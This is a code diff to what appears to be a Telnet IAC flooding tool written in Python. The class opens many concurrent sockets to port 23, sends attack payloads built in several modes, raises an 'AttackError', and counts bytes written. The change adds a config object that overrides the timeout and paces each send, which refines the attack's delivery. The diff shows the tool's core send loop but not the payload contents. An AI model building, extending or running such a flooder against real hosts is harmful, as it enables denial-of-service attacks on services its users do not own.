@@ -95,9 +95,12 @@ def build_payload(mode):
     return build_combined_payload()
 
 class TELNETIAC(object):
-    def __init__(self, concurrency=32, timeout=10.0, mode="combined", port=23, allow_private=False):
+    def __init__(self, concurrency=32, timeout=10.0, mode="combined", port=23, allow_private=False, config=None):
+        self.config = config
         self.concurrency = effective_concurrency(bounded_int(concurrency, "concurrency", 1, MAX_CONCURRENCY))
         self.timeout = bounded_float(timeout, "timeout", 0.1, 60.0)
+        if config is not None and config.timeout:
+            self.timeout = bounded_float(config.timeout, "timeout", 0.1, 60.0)
         self.mode = str(mode or "combined").strip().lower()
         if self.mode not in MODES:
             raise AttackError("mode must be one of %s" % ", ".join(MODES))
@@ -116,6 +119,8 @@ class TELNETIAC(object):
                         sock.connect((host, self.port))
                         socket_registry.register(sock)
                     sock.sendall(payload)
+                    if self.config is not None:
+                        self.config.pace()
                     stats.increment("bytes", len(payload))
                     stats.increment("writes")
                 except Exception:
